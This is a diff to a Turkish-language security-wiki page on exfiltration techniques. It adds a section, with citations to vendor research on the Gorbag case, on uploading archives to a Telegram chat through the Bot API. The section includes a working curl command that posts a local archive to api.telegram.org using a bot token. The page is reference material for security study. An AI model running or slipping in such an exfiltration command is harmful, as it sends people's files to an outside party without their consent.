@@ -292,6 +292,18 @@ Notes:
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Telegram Bot API ile dosya yükleme
+
+Hazırlanan dosyalar arşivlenebilir ve Bot API'nin `sendDocument` yöntemiyle HTTPS üzerinden bir Telegram sohbetine gönderilebilir. Anılan vakada bu kanal, arşivin dışarı sızdırılması için kullanılmıştır.<sup>[[16]](#references)[[17]](#references)</sup>
+
+Gönderenin geçerli bir bot jetonuna ve botun mesaj gönderebileceği bir hedef sohbete ihtiyacı vardır. Sohbeti `chat_id` olarak, yerel arşivi ise multipart/form-data içindeki `document` alanı olarak belirtin. Barındırılan API şu anda belgeleri 50 MB ile sınırlar; başarıyla API hatasını ayırt etmek için JSON'daki `ok` alanını kontrol edin.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
 ## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Dönüş kanalı olarak kayıt defteri kalıntıları
 
 Kod zaten bir derleme veya dokümantasyon çalışanında çalışıyor ve bir paket kayıt defterinde kimlik doğrulaması yapabiliyorsa, kayıt defterinin kendisi bir dönüş kanalı olabilir. GemStuffer örneklerinde yüklerden biri, alınan yanıt dosyalarıyla **yeni bir gem** oluşturdu ve bunu RubyGems'in `/api/v1/gems` uç noktası üzerinden göndermeye çalıştı; diğeri ise alınan yanıtı `README.md` dosyasına yazdı, `.yardopts` yükleyicisini kaldırdı, ve **aynı gem'in yeni bir sürümünü** yayımlamaya çalıştı. Bu, kurulum sırasında çalışan bir kancadan farklıdır ve geçerli bir yayımlama kimlik bilgisi ile dışarıya açık kayıt defteri erişimi gerektirir.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
@@ -673,5 +685,6 @@ Ardından metni kopyalayıp Windows kabuğuna yapıştırın; nc.exe adlı bir d
 - [13] [JFrog Güvenlik Araştırması – GemStuffer analizi](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API’si – gem ve webhook yöntemleri](https://guides.rubygems.org/rubygems-org-api/)
 - [15] [Bitdefender – 3AM Avrupa okullarını hedef aldı](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [16] [Virus Bulletin - Gorbag: Sınırdaki Orklar (teknik inceleme)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag: Sınırdaki Orklar Ukrayna'dan istihbarat topluyor](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot API - belge gönder](https://core.telegram.org/bots/api#senddocument)
